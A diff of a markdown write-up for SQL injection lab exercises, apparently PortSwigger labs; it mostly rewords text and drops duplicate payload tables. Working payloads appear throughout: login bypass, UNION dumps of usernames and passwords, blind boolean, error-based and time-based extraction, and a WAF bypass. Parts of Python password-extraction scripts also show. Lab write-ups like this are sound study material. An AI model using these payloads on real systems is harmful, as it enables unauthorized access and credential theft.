@@ -6,16 +6,16 @@
 
 ## Concept
 
-SQL injection (SQLi) is a vulnerability that occurs when an application places user input directly into a SQL query. Because the input becomes part of the query, an attacker can change what the query does — for example, bypass a filter, read data from other tables, or, in serious cases, modify or delete database data.
+SQL injection (SQLi) is a vulnerability that occurs when an application places user input directly into a SQL query. Because the input becomes part of the query, an attacker can change what the query does. For example, an attacker can bypass a filter, read data from other tables, or, in serious cases, modify or delete database data.
 
 - **What it is / detection:** SQLi = user input concatenated into a query instead of bound as data. Probe with `'` (syntax error), `--` (comment out the rest), and `1=0` vs `1=1` (result flips).
 - **UNION-based (visible):** append `UNION SELECT` to pull another table's rows into the page. Recon first: column count with `ORDER BY n`, then which column displays text.
-- **Blind — conditional responses:** no data returned; a true/false condition changes page content (e.g. "Welcome back" appears/disappears) — boolean oracle; extract length, then characters.
-- **Blind — conditional errors:** page content is identical either way, but a forced error (`1/0`) makes true → `500`, false → `200` — status-code oracle.
-- **Visible error-based:** the error message itself echoes the value (`CAST(... AS int)` fails and prints it) — data leaks in error text, not just status code.
-- **Blind — time delays:** content and status code are identical; a true condition triggers `pg_sleep`, false does not — elapsed-time oracle.
-- **Blind — out-of-band:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).
-- **Prevention:** parameterized queries / prepared statements everywhere; least-privilege DB account. Input filtering alone is not protection.
+- **Blind — conditional responses:** no data returned. A true/false condition changes page content (e.g. "Welcome back" appears/disappears). This is a boolean oracle. Extract length, then characters.
+- **Blind — conditional errors:** page content is identical either way, but a forced error (`1/0`) makes true → `500`, false → `200`. This is a status-code oracle.
+- **Visible error-based:** the error message itself echoes the value (`CAST(... AS int)` fails and prints it). Data leaks in error text, not just status code.
+- **Blind — time delays:** content and status code are identical. A true condition triggers `pg_sleep`, false does not. The oracle is elapsed time.
+- **Blind — out-of-band:** no visible difference at all. The payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).
+- **Prevention:** parameterized queries / prepared statements everywhere. Least-privilege DB account. Input filtering alone is not protection.
 
 ---
 
@@ -30,16 +30,7 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 4. `category=Lifestyle'+OR+1=0--` → `200 OK`, only Lifestyle products.
 5. `category=Lifestyle'+OR+1=1--` → `200 OK`, all products.
 
-**Why it worked:** input broke out of the string literal and became SQL logic; commenting out the `released` filter exposed hidden rows.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Lifestyle'` | `500 Internal Server Error` |
-| 2 | `category=Lifestyle'--` | `200 OK` |
-| 3 | `category=Lifestyle'+OR+1=0--` | `200 OK`, only Lifestyle products |
-| 4 | `category=Lifestyle'+OR+1=1--` | `200 OK`, all products |
+**Why it worked:** the quote broke out of the string literal and became SQL logic. Commenting out the `released` filter exposed hidden rows.
 
 **Screenshots:**
 
@@ -55,7 +46,7 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 
 ![True condition OR 1=1 returns all products](images/01-retrieving-hidden-data/04-or-1-1-all-products.png)
 
-![Lab solved](images/01-retrieving-hidden-data/05-solved.png)
+![Lab completed](images/01-retrieving-hidden-data/05-completed.png)
 
 </details>
 
@@ -68,17 +59,10 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 
 1. Intercept the login request and send it to Repeater.
 2. `username=administrator'` → `500` error.
-3. Forward with `username=administrator'--` — `--` comments out the password check.
+3. Forward with `username=administrator'--`. `--` comments out the password check.
 4. Logged in as `administrator`.
 
 **Why it worked:** `--` commented out the password check, so matching only the username was enough to authenticate.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `username=administrator'` | `500` error |
-| 2 | `username=administrator'--` | Logged in as `administrator` |
 
 **Screenshots:**
 
@@ -101,7 +85,7 @@ SQL injection (SQLi) is a vulnerability that occurs when an application places u
 <details>
 <summary>3. SQL injection attack, querying the database type and version on Oracle</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -115,24 +99,15 @@ Screenshots: none yet.
 **What I did:**
 
 1. Send `category=Gifts` to Repeater.
-2. `category=Gifts'--+` → `200`; `ORDER BY 3--+` → error (two columns).
-3. `UNION SELECT NULL,NULL--+` → `200`.
-4. `UNION SELECT @@version,'VULN'--+` → version string displayed.
+2. `category=Gifts'--+` → `200`.`category=Gifts' ORDER BY 3--+` → error (two columns).
+3. `category=' UNION SELECT NULL,NULL--+` → `200`.
+4. `category=' UNION SELECT @@version,'VULN'--+` → version string displayed.
 
-**Why it worked:** version functions are just expressions — returning one through the text column fingerprints the DBMS for later payloads.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Gifts'--+` | `200 OK` |
-| 2 | `category=Gifts' ORDER BY 3--+` | Error (two columns) |
-| 3 | `category=' UNION SELECT NULL,NULL--+` | `200 OK` |
-| 4 | `category=' UNION SELECT @@version,'VULN'--+` | Version string displayed |
+**Why it worked:** version functions are just expressions. Returning one through the text column fingerprints the DBMS for later payloads.
 
 **Screenshots:**
 
-![Not solved](images/04-db-version-mysql-microsoft/open.png)
+![Lab open](images/04-db-version-mysql-microsoft/open.png)
 
 ![Shop — Gifts category](images/04-db-version-mysql-microsoft/gift-parameter.png)
 
@@ -167,27 +142,17 @@ Screenshots: none yet.
 
 **What I did:**
 
-1. Send `category=Gifts` to Repeater; `ORDER BY 3--` → error (two columns).
-2. `UNION SELECT table_name,NULL FROM information_schema.tables--` → finds `users_zywkdp`.
-3. Column names are `username_ulybzn` and `password_vvuamg`.
-4. `UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--`.
+1. Send `category=Gifts` to Repeater.`category=Gifts' ORDER BY 3--` → error (two columns).
+2. `category=' UNION SELECT table_name,NULL FROM information_schema.tables--` → finds `users_zywkdp`.
+3. `category=' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users_zywkdp'--` → column names are `username_ulybzn` and `password_vvuamg`.
+4. `category=' UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--` → credentials leaked.
 5. Log in as `administrator`.
 
-**Why it worked:** `information_schema` is standard catalog metadata — it tells me the real (randomized) names instead of guessing `users`.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Gifts' ORDER BY 3--` | Error |
-| 2 | `category=' UNION SELECT table_name,NULL FROM information_schema.tables--` | Finds `users_zywkdp` |
-| 3 | `category=' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users_zywkdp'--` | `username_ulybzn`, `password_vvuamg` |
-| 4 | `category=' UNION SELECT username_ulybzn,password_vvuamg FROM users_zywkdp--` | Credentials leaked |
-| 5 | Login as `administrator` | Access granted |
+**Why it worked:** `information_schema` is standard catalog metadata. It tells me the real (randomized) names instead of guessing `users`.
 
 **Screenshots:**
 
-![Not solved](images/05-db-contents-non-oracle/open.png)
+![Lab open](images/05-db-contents-non-oracle/open.png)
 
 ![Shop — Gifts with proxy](images/05-db-contents-non-oracle/params-gift-active-proxy.png)
 
@@ -217,7 +182,7 @@ Screenshots: none yet.
 
 ![Verify credentials](images/05-db-contents-non-oracle/verify-credentials.png)
 
-![Lab solved](images/05-db-contents-non-oracle/success-login-credentials.png)
+![Lab completed](images/05-db-contents-non-oracle/success-login-credentials.png)
 
 </details>
 
@@ -226,7 +191,7 @@ Screenshots: none yet.
 <details>
 <summary>6. SQL injection attack, listing the database contents on Oracle</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -240,28 +205,16 @@ Screenshots: none yet.
 **What I did:**
 
 1. Send `category=Pets` to Repeater.
-2. `category='` → error; `category='--` → `200`.
-3. Column count: `ORDER BY 1/2/3` → `200`, `ORDER BY 4` → `500` (three columns).
+2. `category='` → error.`category='--` → `200`.
+3. Column count: `category=' ORDER BY 1--`, `category=' ORDER BY 2--`, `category=' ORDER BY 3--` → `200`.`category=' ORDER BY 4--` → `500` (three columns).
 4. `category=' UNION SELECT 1,2,3--` → `500`.
 5. `category=' UNION SELECT NULL,NULL,NULL--` → `200`.
 
-**Why it worked:** `ORDER BY` past the last column errors; `NULL` placeholders count columns without type errors.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category='` | Error |
-| 2 | `category='--` | `200 OK` |
-| 3 | `category=' ORDER BY 1--` | `200 OK` |
-| 4 | `category=' ORDER BY 2--` | `200 OK` |
-| 5 | `category=' ORDER BY 3--` | `200 OK` |
-| 6 | `category=' ORDER BY 4--` | `500 Error` |
-| 7 | `category=' UNION SELECT NULL,NULL,NULL--` | `200 OK` |
+**Why it worked:** `ORDER BY` past the last column errors.`NULL` placeholders count columns without type errors.
 
 **Screenshots:**
 
-![Not solved](images/07-union-column-count/access.png)
+![Lab open](images/07-union-column-count/access.png)
 
 ![Shop — Pets category search](images/07-union-column-count/go-to-search-parameter-Pets.png)
 
@@ -298,22 +251,14 @@ Screenshots: none yet.
 
 1. Send `category=Gifts` to Repeater.
 2. `category=Gifts'--` → `200`.
-3. `ORDER BY 4` → error (three columns).
-4. `UNION SELECT NULL,'AAAA',NULL--` → `'AAAA'` reflected.
+3. `category=' ORDER BY 4--` → error (three columns).
+4. `category=' UNION SELECT NULL,'AAAA',NULL--` → `'AAAA'` reflected.
 
 **Why it worked:** only a text column can display arbitrary strings, so it is the column to aim stolen data at.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Gifts'--` | `200 OK` |
-| 2 | `category=' ORDER BY 4--` | Error (three columns) |
-| 3 | `category=' UNION SELECT NULL,'AAAA',NULL--` | `'AAAA'` reflected |
-
 **Screenshots:**
 
-![Not solved](images/08-union-text-column/access.png)
+![Lab open](images/08-union-text-column/access.png)
 
 ![Shop — Gifts category](images/08-union-text-column/Open-Gifts-parameter.png)
 
@@ -345,27 +290,16 @@ Screenshots: none yet.
 **What I did:**
 
 1. Send `category=Gifts` to Repeater.
-2. `category=Gifts'--` → `200`; `ORDER BY 3` → error (two columns).
-3. `UNION SELECT NULL,NULL--` and `...UNION SELECT 'A','B'--` → `200`.
-4. `UNION SELECT username,password from users--` → leaks credentials.
+2. `category=Gifts'--` → `200`.`category=' ORDER BY 3--` → error (two columns).
+3. `category=' UNION SELECT NULL,NULL--` and `category=' UNION SELECT 'A','B'--` → `200`.
+4. `category=' UNION SELECT username,password FROM users--` → credentials leaked.
 5. Log in as `administrator`.
 
 **Why it worked:** UNION appends rows from any table I name, in the column types the original query expects.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Gifts'--` | `200 OK` |
-| 2 | `category=' ORDER BY 3--` | Error (two columns) |
-| 3 | `category=' UNION SELECT NULL,NULL--` | `200 OK` |
-| 4 | `category=' UNION SELECT 'A','B'--` | `200 OK` |
-| 5 | `category=' UNION SELECT username,password FROM users--` | Credentials leaked |
-| 6 | Login as `administrator` | Access granted |
-
 **Screenshots:**
 
-![Not solved](images/09-union-retrieve-data/access.png)
+![Lab open](images/09-union-retrieve-data/access.png)
 
 ![Shop — Gifts category](images/09-union-retrieve-data/Open-Gifts-parameter.png)
 
@@ -395,7 +329,7 @@ Screenshots: none yet.
 
 ![Login — administrator](images/09-union-retrieve-data/login.png)
 
-![Lab solved](images/09-union-retrieve-data/success-login.png)
+![Lab completed](images/09-union-retrieve-data/success-login.png)
 
 </details>
 
@@ -407,27 +341,17 @@ Screenshots: none yet.
 **What I did:**
 
 1. Send `category=Pets` to Repeater.
-2. `ORDER BY 3` → error (two columns).
-3. `UNION SELECT NULL,'B'--` → `200` (second column holds text).
-4. `UNION SELECT NULL,username||password from users--` → `200`.
-5. Add separator: `UNION SELECT NULL,username||'_'||password from users--`.
+2. `category=' ORDER BY 3--` → error (two columns).
+3. `category=' UNION SELECT NULL,'B'--` → `200` (second column holds text).
+4. `category=' UNION SELECT NULL,username||password FROM users--` → `200`.
+5. Add separator: `category=' UNION SELECT NULL,username||'_'||password FROM users--` → concatenated values.
 6. Log in as `administrator`.
 
 **Why it worked:** string concatenation (`||`) packs several values into the one text column the page displays.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=' ORDER BY 3--` | Error (two columns) |
-| 2 | `category=' UNION SELECT NULL,'B'--` | `200 OK` |
-| 3 | `category=' UNION SELECT NULL,username||password FROM users--` | `200 OK` |
-| 4 | `category=' UNION SELECT NULL,username||'_'||password FROM users--` | Concatenated values |
-| 5 | Login as `administrator` | Access granted |
-
 **Screenshots:**
 
-![Not solved](images/10-union-multiple-values/access.png)
+![Lab open](images/10-union-multiple-values/access.png)
 
 ![Shop — Pets category](images/10-union-multiple-values/Open-Pets-parameter.png)
 
@@ -473,7 +397,7 @@ Screenshots: none yet.
 
 ![Login — administrator](images/10-union-multiple-values/login.png)
 
-![Lab solved](images/10-union-multiple-values/success-login.png)
+![Lab completed](images/10-union-multiple-values/success-login.png)
 
 </details>
 
@@ -492,7 +416,7 @@ Screenshots: none yet.
 6. Chars: `...AND (SELECT SUBSTRING(password,1,1)='a' FROM users WHERE username='administrator')='a'--+`.
 7. Log in as `administrator`.
 
-**Why it worked:** the "Welcome back" message is a boolean oracle — true conditions keep it, false ones remove it, so data leaks one bit at a time.
+**Why it worked:** the "Welcome back" message is a boolean oracle. True conditions keep it, false ones remove it, so data leaks one bit at a time.
 
 **Code — Python (`blind-sql-injection-conditional-responses.py`):**
 
@@ -525,19 +449,9 @@ for position in range(1, 31):
 print(f"\nPassword: {password}")
 ```
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...'` | "Welcome back" disappears |
-| 2 | `TrackingId=...'--+` | Message returns |
-| 3 | `TrackingId=...AND (SELECT 'a' FROM users LIMIT 1)='a'--+` | Confirms `users` table |
-| 4 | `TrackingId=...LENGTH(password)>19--+` | True → length 20 |
-| 5 | `TrackingId=...SUBSTRING(password,1,1)='a'--+` | Character extraction |
-
 **Screenshots:**
 
-![Not solved](images/11-blind-conditional-responses/open.png)
+![Lab open](images/11-blind-conditional-responses/open.png)
 
 ![Login page](images/11-blind-conditional-responses/go-my-login.png)
 
@@ -567,7 +481,7 @@ print(f"\nPassword: {password}")
 
 ![Login — administrator](images/11-blind-conditional-responses/login-administrator.png)
 
-![Lab solved](images/11-blind-conditional-responses/solved.png)
+![Lab completed](images/11-blind-conditional-responses/completed.png)
 
 </details>
 
@@ -579,7 +493,7 @@ print(f"\nPassword: {password}")
 **What I did:**
 
 1. Send the `TrackingId` request to Repeater.
-2. Conditional error (Oracle): `TrackingId=...' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a'--` → `500`; `(1=2)` → `200`.
+2. Conditional error (Oracle): `TrackingId=...' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a'--` → `500`.`(1=2)` → `200`.
 3. Length: `...CASE WHEN LENGTH(password)>1 THEN TO_CHAR(1/0) ELSE 'a' END ...='a'--`.
 4. Chars: `...CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE 'a' END ...='a'--`.
 5. Log in as `administrator`.
@@ -642,18 +556,9 @@ for position in range(1, 21):
 print(f"\nPassword: {password}")
 ```
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END...='a'--` | `500` (true) |
-| 2 | `TrackingId=...CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE 'a' END...='a'--` | `200` (false) |
-| 3 | `TrackingId=...LENGTH(password)>1...` | Status-code oracle for length |
-| 4 | `TrackingId=...SUBSTR(password,1,1)='a'...` | Status-code oracle for chars |
-
 **Screenshots:**
 
-![Not solved](images/12-blind-conditional-errors/01-access.png)
+![Lab open](images/12-blind-conditional-errors/01-access.png)
 
 ![Open the lab page](images/12-blind-conditional-errors/02-open-pages.png)
 
@@ -685,7 +590,7 @@ print(f"\nPassword: {password}")
 
 ![Login — administrator](images/12-blind-conditional-errors/16-administrator-login.png)
 
-![Lab solved](images/12-blind-conditional-errors/17-login-success.png)
+![Lab completed](images/12-blind-conditional-errors/17-login-success.png)
 
 </details>
 
@@ -698,26 +603,16 @@ print(f"\nPassword: {password}")
 
 1. Send the `TrackingId` request to Repeater.
 2. `TrackingId=...'` and `TrackingId=...--` to confirm.
-3. `TrackingId=... ' AND CAST((SELECT 1) AS int)--`.
-4. Username: `... ' AND 1=CAST((SELECT username FROM users) AS int)--`.
-5. Password: `... ' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`.
+3. `TrackingId=... ' AND CAST((SELECT 1) AS int)--` → error-based test (error returned).
+4. Username: `... ' AND 1=CAST((SELECT username FROM users) AS int)--` → username in error.
+5. Password: `... ' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` → password in error.
 6. Log in as `administrator`.
 
-**Why it worked:** invalid CAST makes the DBMS echo the value it failed to convert — the error message itself becomes the exfiltration channel.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...'` | Error |
-| 2 | `TrackingId=...--` | Confirmed |
-| 3 | `TrackingId=... AND CAST((SELECT 1) AS int)--` | Error-based test |
-| 4 | `TrackingId=... AND 1=CAST((SELECT username FROM users) AS int)--` | Username in error |
-| 5 | `TrackingId=... AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` | Password in error |
+**Why it worked:** invalid CAST makes the DBMS echo the value it failed to convert. The error message itself becomes the exfiltration channel.
 
 **Screenshots:**
 
-![Not solved](images/13-visible-error-based/01-access.png)
+![Lab open](images/13-visible-error-based/01-access.png)
 
 ![Send TrackingId to Repeater](images/13-visible-error-based/02-send-to-repeater.png)
 
@@ -739,7 +634,7 @@ print(f"\nPassword: {password}")
 
 ![Login — administrator](images/13-visible-error-based/11-administrator-login.png)
 
-![Lab solved](images/13-visible-error-based/12-solved.png)
+![Lab completed](images/13-visible-error-based/12-completed.png)
 
 </details>
 
@@ -755,15 +650,9 @@ print(f"\nPassword: {password}")
 
 **Why it worked:** when neither content nor status codes change, response time still encodes the boolean answer.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...'||(SELECT pg_sleep(10))||'--` | ~10 second delay |
-
 **Screenshots:**
 
-![Not solved](images/14-blind-time-delays/access.png)
+![Lab open](images/14-blind-time-delays/access.png)
 
 ![Capture request to Repeater](images/14-blind-time-delays/capture-request-repeater.png)
 
@@ -841,18 +730,9 @@ for pos in range(1, max_length + 1):
 print(f"\n[+] Password: {password}")
 ```
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `TrackingId=...'||(SELECT pg_sleep(10))||'--` | ~10 s delay |
-| 2 | `TrackingId=...'||CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END--` | Delayed if true |
-| 3 | `TrackingId=...LENGTH(password)=20 THEN pg_sleep(10)...` | Length oracle |
-| 4 | `TrackingId=...SUBSTRING(password,1,1)='a' THEN pg_sleep(10)...` | Character oracle |
-
 **Screenshots:**
 
-![Not solved](images/15-blind-time-delays-info-retrieval/access.png)
+![Lab open](images/15-blind-time-delays-info-retrieval/access.png)
 
 ![Capture request to Repeater](images/15-blind-time-delays-info-retrieval/capture-request-repeater.png)
 
@@ -889,7 +769,7 @@ print(f"\n[+] Password: {password}")
 <details>
 <summary>16. Blind SQL injection with out-of-band interaction</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -900,7 +780,7 @@ Screenshots: none yet.
 <details>
 <summary>17. Blind SQL injection with out-of-band data exfiltration</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -916,26 +796,16 @@ Screenshots: none yet.
 1. Capture the `POST /product/stock` request and send it to Repeater.
 2. Plain SQLi is blocked by the WAF (`1; select pg_sleep(10)--`).
 3. Hex-encode the XML entities of the payload (Hackvertor) to bypass the filter.
-4. Encoded `ORDER BY 4--` → error; `UNION SELECT NULL--` → `200`.
+4. Encoded `ORDER BY 4--` → error.`UNION SELECT NULL--` → `200`.
 5. Enumerate tables/columns via `information_schema` (hex-encoded).
 6. `UNION SELECT username||'~'||password FROM users--` → extract credentials.
 7. Log in as `administrator`.
 
-**Why it worked:** the WAF inspected the encoded form while the back-end decoded the XML entities first — filter and parser disagreed on the payload.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `1; select pg_sleep(10)--` | Blocked by WAF |
-| 2 | Hex-encoded `ORDER BY 4--` | Error |
-| 3 | Hex-encoded `UNION SELECT NULL--` | `200 OK` |
-| 4 | Hex-encoded `UNION SELECT username||'~'||password FROM users--` | Credentials extracted |
-| 5 | Login as `administrator` | Access granted |
+**Why it worked:** the WAF inspected the encoded form while the back-end decoded the XML entities first. Filter and parser disagreed on the payload.
 
 **Screenshots:**
 
-![Not solved](images/18-xml-filter-bypass/open.png)
+![Lab open](images/18-xml-filter-bypass/open.png)
 
 ![Capture POST /product/stock](images/18-xml-filter-bypass/capture-xml-request-repeater.png)
 
@@ -961,6 +831,6 @@ Screenshots: none yet.
 
 ![Login — administrator](images/18-xml-filter-bypass/administrator-login.png)
 
-![Lab solved](images/18-xml-filter-bypass/solved.png)
+![Lab completed](images/18-xml-filter-bypass/completed.png)
 
 </details>
